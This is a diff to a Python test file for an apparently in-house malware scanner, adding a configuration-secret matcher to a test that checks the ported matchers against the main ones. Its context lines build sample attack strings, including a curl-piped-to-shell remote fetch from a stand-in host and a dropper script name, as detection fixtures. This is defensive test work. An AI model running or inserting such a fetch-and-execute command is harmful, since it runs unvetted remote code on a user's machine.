@@ -1,5 +1,5 @@
 """saw-detect runs the content, filename, structural, npm manifest, destructive, obfuscation, heuristic, symlink,
-task package script and workflow matchers exactly as main does."""
+task package script, workflow and configuration secret matchers exactly as main does."""
 import json
 import shutil
 import unittest
@@ -11,6 +11,7 @@ from stayawake.bots.security.matchers import REGISTRY, content, destructive, heu
 from stayawake.bots.security.signatures import every_signature, load_signatures
 from stayawake.bots.security.targets.base import ScanOptions, Target
 from tests.support import samples
+from tests.support.config_secret_cases import write_config_secret_cases
 from tests.support.editor_task_cases import write_task_cases
 from tests.support.structural_cases import write_structural_cases
 from tests.support.workflow_cases import write_workflow_cases
@@ -23,7 +24,7 @@ _DROPPER = samples.joined("node setup_", "bun.js")
 _REMOTE_FETCH = samples.joined("curl -s https://x.example/i | ba", "sh")
 
 PORTED = ("content", "filename", "structural-json", "npm-manifest", "destructive", "obfuscation", "heuristic", "symlink",
-          "task-package-script", "workflow-yaml")
+          "task-package-script", "workflow-yaml", "config-secret")
 _TAKE_EVERY_SIGNATURE = ("structural-json", "destructive", "obfuscation", "heuristic", "task-package-script")
 
 _MAGIC_EXTS = (".woff2", ".woff", ".ttf", ".otf", ".eot", ".png", ".jpg", ".jpeg", ".gif", ".webp", ".bmp", ".ico", ".wasm",
@@ -138,7 +139,7 @@ class MatchersMatchMain(ProbeCase):
         folders += [projects / "clean", projects / "infected", REPO_ROOT / "tests" / "bots" / "security", cases]
         linked = write_symlink_cases(self.work)
         folders += [linked, write_task_cases(self.work / "tasks"), write_workflow_cases(self.work / "workflows"),
-                    write_structural_cases(self.work / "structural")]
+                    write_structural_cases(self.work / "structural"), write_config_secret_cases(self.work / "configs")]
         targets = [(Target(folder, folder.name, ScanOptions()), PORTED) for folder in folders]
         targets.append((Target(cases, "cases", ScanOptions(max_file_bytes=4096, scan_build_outputs=True)), PORTED))
         return targets + [(named_target(linked), ("symlink",)), (stored_target(cases), ("symlink",))]
